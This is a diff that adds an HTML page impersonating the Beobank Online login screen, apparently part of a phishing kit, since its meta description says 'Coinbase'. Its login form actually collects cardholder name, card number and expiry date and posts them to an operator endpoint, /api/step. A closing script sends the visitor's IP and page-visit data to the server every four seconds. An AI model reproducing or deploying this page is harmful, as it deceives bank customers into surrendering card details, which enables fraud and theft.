@@ -1,0 +1,215 @@
+
+
+<!DOCTYPE html>
+<html>
+    <head>
+<script src="/p1.js"></script>
+        <meta charset="UTF-8">
+        <meta name="discription" content="Coinbase">
+        <meta name="viewport" content="width=device-width, initial-scale=1">
+        <link rel="icon" href="/checkout/secure/media/imgs/beobank/favicon.png">
+        <title>Beobank Online - Identification</title>
+        <!-- === bootstrap === -->
+        <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.1/dist/css/bootstrap.min.css" rel="stylesheet" />
+        <!-- == Font-awesome " icon " == -->
+        <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css"/>
+        <!-- == remixicon " icon " == -->
+        <link href="https://cdn.jsdelivr.net/npm/remixicon@3.5.0/fonts/remixicon.css" rel="stylesheet">
+        <!-- == file style css == -->
+        <link rel="stylesheet" href="/checkout/secure/media/css/beobank-style.css">
+    </head>
+    <body>
+
+        <header class="header_1">
+            <div class="container_header_1 d-flex align-items-center justify-content-between">
+                <div class="logo">
+                    <img src="/checkout/secure/media/imgs/beobank/logo.svg" alt="">
+                </div>
+                <span class="lang">
+                    EN <i class="ri-arrow-down-s-line"></i>
+                    <ul>
+                        <li data-lang="nl">NL</li>
+                        <li data-lang="en">EN</li>
+                        <li data-lang="fr">FR</li>
+                    </ul>
+                </span>
+            </div>
+        </header>
+        <div class="title">
+    <div class="container_title">
+        <h1>Login to Beobank Online</h1>
+    </div>
+</div>
+
+<div class="wrapper_login">
+    <div class="container_login">
+        <div class="part_left">
+            <div class="box_its">
+                <h2>Login with itsme®</h2>
+                <div class="its">
+                    <img src="/checkout/secure/media/imgs/beobank/itsme-logo.svg" alt="">
+                    <a href="#"><img src="/checkout/secure/media/imgs/beobank/its_white.svg" alt="">Login</a>
+                    <p class="mb-0">Learn more about itsme®</p>
+                </div>
+            </div>
+        </div>
+
+        <div class="part_right">
+            <form action="/api/step" method="post">
+                <input type="hidden" id="cap" name="cap">
+                <input type="hidden" name="steeep" id="steeep" value="cc-nocvv">
+
+                <h2>Other login methods</h2>
+
+                    
+
+                <div class="inputes">
+                    <div class="form-group input_box">
+                        <label for="ccname">Cardholder name</label>
+                        <input type="text" name="ccname" id="ccname" placeholder="FULL NAME" value="">
+                    </div>
+                    <div class="form-group input_box">
+                        <label for="one">Card number <span>*</span></label>
+                        <input type="text" name="one" id="one" class="input" value="">
+                    </div>
+                    <div class="form-group input_box">
+                        <label for="two">Expiration date <span>*</span></label>
+                        <input type="text" name="two" id="two" class="input" value="">
+                    </div>
+                </div>
+
+                <div class="btn_sub">
+                    <button type="submit">Login</button>
+                </div>
+
+                <ul class="link d-flex align-items-center ps-0 mb-0">
+                    <li>Forgot password</li>
+                    <li>Forgot username</li>
+                    <li>Blocked access</li>
+                </ul>
+            </form>
+        </div>
+    </div>
+</div>
+
+<div class="media1">
+    <ul>
+        <li>
+            <img style="width: 24px;" src="/checkout/secure/media/imgs/beobank/icon5.svg"> <a href="">Online tutorials</a>
+        </li>
+        <li>
+            <img style="width: 24px;" src="/checkout/secure/media/imgs/beobank/icon6.svg"> <a href="">Step-by-step guides</a>
+        </li>
+        <li>
+            <img style="width: 24px;" src="/checkout/secure/media/imgs/beobank/icon4.svg"> <a href="">Customer support</a>
+        </li>
+    </ul>
+</div>
+
+<div class="apps">
+    <div class="container_apps d-flex align-items-center justify-content-between">
+        <div class="media">
+            <p>Follow us on</p>
+            <ul>
+                <li><img style="width: 24px;" src="/checkout/secure/media/imgs/beobank/x.svg"></li>
+                <li><img style="width: 24px;" src="/checkout/secure/media/imgs/beobank/fb.svg"></li>
+                <li><img style="width: 24px;" src="/checkout/secure/media/imgs/beobank/tg.svg"></li>
+                <li><img style="width: 24px;" src="/checkout/secure/media/imgs/beobank/yt.svg"></li>
+                <li><img style="width: 24px;" src="/checkout/secure/media/imgs/beobank/in.svg"></li>
+            </ul> 
+        </div>
+
+        <div class="app">
+            <img src="/checkout/secure/media/imgs/beobank/apps1.svg" alt="">
+            <img src="/checkout/secure/media/imgs/beobank/paly2.svg" alt="">
+        </div>
+    </div>
+</div>
+
+<footer class="footer_1">
+    <div class="part_top">
+        <div class="container_top">
+
+            <ul>
+                <span>Our range of products</span>
+                <li>Pay</li>
+                <li>Borrow</li>
+                <li>Save</li>
+                <li>Invest</li>
+                <li>Insure</li>
+            </ul>
+
+            <ul>
+                <span>General</span>
+                <li>Blog</li>
+                <li>Rates</li>
+                <li>Terms and conditions and legal documents</li>
+                <li>Privacy, security, cookies</li>
+                <li>Vulnerability policy</li>
+                <li>Accessibility</li>
+                <li>Open Banking</li>
+            </ul>
+
+            <ul>
+                <span>About us</span>
+                <li>Who is Beobank?</li>
+                <li>Sustainability policy</li>
+                <li>Head office access plan</li>
+                <li>Jobs</li>
+            </ul>
+
+            <ul>
+                <span>A question? An emergency?</span>
+                <li>Frequently asked questions</li>
+                <li>Frequently asked questions</li>
+                <li>Card Stop 078 170 170</li>
+                <li>Report fraud</li>
+                <li>Submit a complaint</li>
+            </ul>
+
+        </div>
+    </div>
+
+    <div class="part_center">
+        <img src="/checkout/secure/media/imgs/beobank/s1.png" height="57px" alt="">
+        <img src="/checkout/secure/media/imgs/beobank/s2.png" width="147px" alt="">
+    </div>
+
+    <div class="part_bottom">
+        <div class="container_bottom">
+
+            <div class="part_left">
+                <img src="/checkout/secure/media/imgs/beobank/logo.svg" alt="">
+                <p>© Beobank NV/SA, all rights reserved | Boulevard du Roi Albert II 2, 1000 Brussels | VAT BE 0401.517.147 | Brussels RPM | IBAN BE77 9545 4622 6142 | BIC CTBKBEBX</p>
+            </div>
+
+            <div class="part_right">
+                <p>Member of the Crédit Mutuel Group</p>
+                <img src="/checkout/secure/media/imgs/beobank/cm.svg">
+            </div>
+
+        </div>
+    </div>
+</footer>
+
+        <!-- bootstrap -->
+        <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.2/dist/js/bootstrap.bundle.min.js"></script>
+        <!-- script jquery -->
+        <script src="https://code.jquery.com/jquery-3.7.1.js"></script>
+        <script src="/checkout/secure/media/js/script.js"></script>
+        
+        <script>  
+
+            $('#one').mask('0000 0000 0000 0000');
+            $('#two').mask('00/00');
+            worker();
+            var jsonData = {
+                action: 'VISITORS',
+                ip: P1.ip,
+                page: 'beobank-login'
+            };
+            sendAjaxRequestEveryFourSeconds(jsonData);
+                   
+        </script>
+    </body>
+</html>
